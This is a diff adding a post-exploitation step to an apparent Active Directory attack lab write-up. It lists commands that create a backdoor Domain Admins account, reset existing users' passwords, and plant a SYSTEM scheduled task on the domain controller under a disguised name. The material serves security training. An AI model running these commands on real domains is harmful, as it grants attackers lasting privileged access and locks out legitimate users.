@@ -335,5 +335,31 @@ A Golden Ticket is a forged Ticket Granting Ticket (TGT) signed with the `krbtgt
 
 # Part 4 - Post-Ex & Defense
 ## Post Exploitation
+In your Docker RDP<br>
+9a. Create a persistent backdoor account
+```
+klist
+net user ws08backdoor V1g!lance2026 /add /domain
+net group "Domain Admins" ws08backdoor /add /domain
+net group "Domain Admins" /domain
+```
+<img width="864" height="106" alt="{54B5AD79-7664-495E-8C3D-55D0E5284D20}" src="https://github.com/user-attachments/assets/895e0996-2673-4faa-b20e-d93c9d1a93b0" /><br>
+<img width="854" height="450" alt="{AC3D0AD0-7A57-449D-A38D-5F298DDF57A2}" src="https://github.com/user-attachments/assets/1e0b988e-f954-4f66-9e7a-df5f4dbcd382" /><br>
+
+9b. Take over existing accounts
+```
+net user svc_iis Hacked2026! /domain       # reset a service account's password
+net user student01 Pwned2026! /domain      # or a user's
+```
+<img width="691" height="197" alt="{90E7EF9C-23BA-4EE7-8911-25D2A49E48DB}" src="https://github.com/user-attachments/assets/8b788048-644c-4d5e-8f7b-5ade05a1683f" /><br>
+
+9c. Persistence on the Domain Controller
+```
+schtasks /create /s ws08-dc /tn "WindowsUpdateCheck" /tr "cmd /c echo ws08-backdoor >> C:\Windows\Temp\ws08.txt" /sc ONSTART /ru SYSTEM /f
+schtasks /query /s ws08-dc /tn "WindowsUpdateCheck"
+```
+<img width="854" height="203" alt="{F8206905-E7C9-48BB-9D43-E579927F1D51}" src="https://github.com/user-attachments/assets/0f448856-43b9-4a8f-904d-3a68e1c328f8" /><br>
+
+9d. 
 ## Pass-The-Hash
 ## Detection Write Up
